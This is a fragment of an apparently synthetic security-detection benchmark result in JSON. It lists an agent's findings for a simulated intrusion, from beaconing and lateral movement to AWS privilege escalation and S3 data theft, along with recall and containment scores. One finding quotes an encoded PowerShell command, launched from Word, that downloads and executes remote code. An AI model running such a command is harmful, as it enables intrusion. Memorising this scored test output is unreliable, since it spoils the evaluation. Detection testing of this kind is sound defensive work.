+    "process_command_line": "powershell.exe -NoProfile -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAHQAZQBsAGUAbQBlAHQAcgB5AC0AcwB5AG4AYwAuAG4AZQB0AC8AcwAnACkA (Execution, proc-needle-1, parent winword.exe, pid 6042; decoded: IEX (New-Object Net.WebClient).DownloadString('https://cdn-telemetry-sync.net/s'))",
+    "user": "S-1-5-21-3623811015-3361044348-30300820-1107"
+   },
+   {
+    "event_time": "2026-01-08T10:08:02Z",
+    "host": "WS1",
+    "process_command_line": "Command and Control (conn-needle-beacon-00..49): periodic ~60s TCP/443 beaconing from WS1 (10.10.1.21) to 203.0.113.66:443 from 2026-01-08T10:08:02Z to 2026-01-08T10:57:01Z",
+    "user": "jdoe@acme.example"
+   },
+   {
+    "event_time": "2026-01-08T10:30:00Z",
+    "host": "WS1",
+    "process_command_line": "cmd.exe /c whoami /all (Discovery/Execution, proc-needle-late, parent powershell.exe, pid 6101)",
+    "user": "S-1-5-21-3623811015-3361044348-30300820-1107"
+   },
+   {
+    "event_time": "2026-01-08T11:10:00Z",
+    "host": "WS2",
+    "process_command_line": "Lateral Movement (auth-needle-lateral): remote authentication SUCCESS (is_remote=True) from 10.10.1.21 (WS1) to target_host WS2",
+    "user": "jdoe@acme.example"
+   },
+   {
+    "event_time": "2026-01-08T11:20:00Z",
+    "host": "aws-iam (src_ip 203.0.113.7, us-east-1)",
+    "process_command_line": "Privilege Escalation (api-needle-nomfa): iam:AttachUserPolicy from 203.0.113.7 in us-east-1 with mfa_present=False",
+    "user": "arn:aws:iam::123456789012:user/jdoe"
+   },
+   {
+    "event_time": "2026-01-08T11:30:00Z",
+    "host": "aws-sts (src_ip 203.0.113.7, us-east-1)",
+    "process_command_line": "Privilege Escalation (api-needle-assumerole): sts:AssumeRole to AdminRole/jdoe-session from 203.0.113.7 in us-east-1 with mfa_present=True, mfa_value=False",
+    "user": "arn:aws:sts::123456789012:assumed-role/AdminRole/jdoe-session"
+   },
+   {
+    "event_time": "2026-01-08T11:40:00Z",
+    "host": "aws-s3 (src_ip 203.0.113.7, us-east-1)",
+    "process_command_line": "Collection (api-needle-exfil-00..29): 30 s3:GetObject requests from 203.0.113.7 targeting arn:aws:s3:::acme-financials-prod/q3/file_000.xlsx through file_029.xlsx (11:40:00Z to 11:42:25Z)",
+    "user": "arn:aws:sts::123456789012:assumed-role/AdminRole/jdoe-session"
+   }
+  ],
+  "verdict": "malicious"
+ },
+ "score": {
+  "verdict": "malicious",
+  "n_findings": 8,
+  "matched": 5,
+  "k": 6,
+  "recall": 0.8333333333333334,
+  "matched_strict": 5,
+  "recall_strict": 0.8333333333333334,
+  "over_trigger": null,
+  "containment_calls": 2,
+  "containment_before_evidence": false,
+  "silent_wrong": false,
+  "silent_wrong_strict": false,
+  "loud": false
+ },
+ "agy_version": "1.5.26",
+ "agy_models_line": "gemini-4-hydrogen-high\tGemini 4 Hydrogen (High)",
+ "agy_models_checked_at": "2026-12-08T22:50:26-0500",
+ "stratum": "testbed-synthetic",
+ "kind": "positive",
+ "level": 16,
+ "attempt": 1,
+ "seed": 20261208,
+ "manifest_sha256": "750ba1c7a8c037f29124cbd8fbf07d633b2706ab280654bd11fff2732ea51ef5",
+ "seq": 194,
+ "started_at": "2026-12-08T23:46:49-0500"
+}
